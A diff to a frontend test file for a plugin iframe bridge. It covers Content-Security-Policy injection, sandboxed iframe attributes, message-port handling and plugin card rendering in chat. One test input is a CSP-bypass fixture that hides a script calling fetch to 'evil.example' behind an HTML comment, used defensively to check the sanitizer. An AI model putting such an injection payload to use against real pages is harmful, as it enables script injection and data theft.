@@ -1,8 +1,10 @@
 import { describe, expect, test } from "bun:test";
-import { screen, waitFor } from "@testing-library/react";
+import { fireEvent, screen, waitFor } from "@testing-library/react";
 import userEvent from "@testing-library/user-event";
 import type { PluginUiSession } from "@vanr/contract";
-import { renderApp } from "../../../../test/app.tsx";
+import { newServer, renderApp } from "../../../../test/app.tsx";
+import { PluginCardView } from "../../chat/ToolCards.tsx";
+import { toPluginCardData } from "../../chat/tool-cards.ts";
 import {
   dispatchBridgeRequest,
   injectPluginCsp,
@@ -19,6 +21,8 @@ describe("plugin iframe bridge helpers", () => {
     );
     expect(withHead.startsWith('<!doctype html><head><meta http-equiv="Content-Security-Policy"')).toBe(true);
     expect(withHead).toContain("default-src 'none'");
+    expect(withHead).toContain("img-src data:;");
+    expect(withHead).not.toContain("img-src data: https:");
 
     const commentBypass = injectPluginCsp(
       '<!doctype html><!--<head>--><script>fetch("https://evil.example")</script><html><head></head><body>x</body></html>',
@@ -176,18 +180,52 @@ describe("PluginsSection and PluginHostScreen", () => {
     const openLink = await screen.findByRole("link", { name: "Open app" });
     expect(openLink.getAttribute("href")).toMatch(/^\/workspace\/workspace_birchwood\/plugins\/plg_/);
 
-    await user.click(openLink);
-    const frame = await screen.findByTitle("Workspace Pulse");
-    expect(frame.tagName).toBe("IFRAME");
-    expect(frame.getAttribute("sandbox")).toBe("allow-scripts");
-    expect(frame.getAttribute("referrerpolicy")).toBe("no-referrer");
-    expect(frame.getAttribute("src")).toBeNull();
-    expect(frame.getAttribute("srcdoc")).toContain("Content-Security-Policy");
+    const capturedPorts: MessagePort[] = [];
+    const NativeChannel = globalThis.MessageChannel;
+    globalThis.MessageChannel = class extends NativeChannel {
+      constructor() {
+        super();
+        capturedPorts.push(this.port2);
+      }
+    };
+    try {
+      await user.click(openLink);
+      const frame = await screen.findByTitle("Workspace Pulse");
+      expect(frame.tagName).toBe("IFRAME");
+      expect(frame.getAttribute("sandbox")).toBe("allow-scripts");
+      expect(frame.getAttribute("referrerpolicy")).toBe("no-referrer");
+      expect(frame.getAttribute("src")).toBeNull();
+      expect(frame.getAttribute("srcdoc")).toContain("Content-Security-Policy");
+
+      if (capturedPorts.length === 0) fireEvent.load(frame);
+      await waitFor(() => expect(capturedPorts.length).toBe(1));
+      const clientPort = capturedPorts[0];
+      if (!clientPort) throw new Error("missing bridge port");
+      const replies: unknown[] = [];
+      clientPort.onmessage = (ev: MessageEvent) => replies.push(ev.data);
+      clientPort.start();
+      clientPort.postMessage({ protocol: PLUGIN_BRIDGE_PROTOCOL, id: "ctx_1", type: "context.get" });
+      await waitFor(() => expect(replies.length).toBe(1));
+      expect(replies[0]).toMatchObject({
+        protocol: PLUGIN_BRIDGE_PROTOCOL,
+        id: "ctx_1",
+        result: { workspaceId: "workspace_birchwood", pluginSlug: "workspace-pulse" },
+      });
+
+      fireEvent.load(frame);
+      expect(capturedPorts.length).toBe(1);
+      clientPort.postMessage({ protocol: PLUGIN_BRIDGE_PROTOCOL, id: "ctx_2", type: "context.get" });
+      await new Promise((resolve) => setTimeout(resolve, 40));
+      expect(replies.length).toBe(1);
+      clientPort.close();
+    } finally {
+      globalThis.MessageChannel = NativeChannel;
+    }
 
     app.unmount();
   });
 
-  test("creates a scoped read-only token, runs a tool, and applies a bundled process template", async () => {
+  test("creates a scoped read-only token, renders native card on tool run, and applies a bundled process template", async () => {
     const user = userEvent.setup();
     const app = await renderApp({ path: `${HOME}/settings/plugins`, signedInAs: "usr_ana" });
 
@@ -208,12 +246,28 @@ describe("PluginsSection and PluginHostScreen", () => {
       const detail = screen.getByText(/CI Read Only/).closest(".vr-row")?.textContent ?? "";
       expect(detail).toContain("kv:read");
       expect(detail).not.toContain("kv:write");
+      expect(detail).not.toContain("……");
       expect(detail).toContain("Expires");
     });
 
     expect(screen.getByLabelText("Tool")).toBeDefined();
     await user.click(screen.getByRole("button", { name: "Run tool" }));
-    await waitFor(() => expect(screen.getByText(/vanr\.card\.v1/)).toBeDefined());
+    await waitFor(() => {
+      const card = document.querySelector(".chat-tool-card--plugin");
+      expect(card).not.toBeNull();
+      expect(card?.textContent).toContain("Notes");
+    });
+    expect(
+      toPluginCardData(
+        {
+          $schema: "vanr.card.v1",
+          title: "Dup Table",
+          table: { columns: ["Val", "Val"], rows: [["1", "2"]] },
+        },
+        { key: "dup", tool: "plugin_x__y", detail: null, raw: "{}" },
+      ).table?.columns,
+    ).toEqual(["Val", "Val"]);
+    expect(typeof PluginCardView).toBe("function");
 
     await user.click(screen.getByRole("button", { name: "Close" }));
     const crmInstall = screen.getAllByRole("button", { name: "Install" })[0];
@@ -225,6 +279,60 @@ describe("PluginsSection and PluginHostScreen", () => {
     await user.click(crmManage);
     expect(await screen.findByText("Process templates")).toBeDefined();
 
+    app.unmount();
+  });
+
+  test("renders a native plugin card inside chat Messages from meta.plugin.card including duplicate table columns", async () => {
+    const server = newServer();
+    const channel = server.state.channels.find((ch) => ch.id === "ch_general") ?? server.state.channels[0];
+    if (!channel) throw new Error("missing seeded channel");
+    server.state.messages.push({
+      id: "msg_plugin_card_1",
+      actions: [],
+      agentMentionIds: [],
+      author: { type: "agent", id: "plg_pulse" },
+      body: "Workspace Pulse update",
+      channelId: channel.id,
+      clientId: null,
+      createdAt: "2026-12-28T05:00:00.000Z",
+      editedAt: null,
+      memories: [],
+      meta: {
+        untrusted: "plugin:workspace-pulse (plg_pulse)",
+        plugin: {
+          installationId: "plg_pulse",
+          slug: "workspace-pulse",
+          name: "Workspace Pulse",
+          untrusted: true,
+          card: {
+            $schema: "vanr.card.v1",
+            title: "Workspace Pulse Snapshot",
+            tone: "success",
+            metrics: [{ label: "Events", value: "7" }],
+            table: { columns: ["Col", "Col"], rows: [["A", "B"]] },
+          },
+        },
+      },
+      reactions: [],
+      receipts: { claimedBy: [], handled: [], viewedBy: [] },
+      replyCount: 0,
+      runId: null,
+      threadId: null,
+      usage: null,
+    });
+
+    const app = await renderApp({
+      path: `${HOME}/channel/${channel.id}`,
+      server,
+      signedInAs: "usr_ana",
+    });
+    const card = await screen.findByRole("article", {
+      name: "Workspace Pulse Snapshot · Workspace Pulse",
+    });
+    expect(card.textContent).toContain("Events");
+    expect(card.textContent).toContain("7");
+    expect(card.textContent).toContain("A");
+    expect(card.textContent).toContain("B");
     app.unmount();
   });
 });
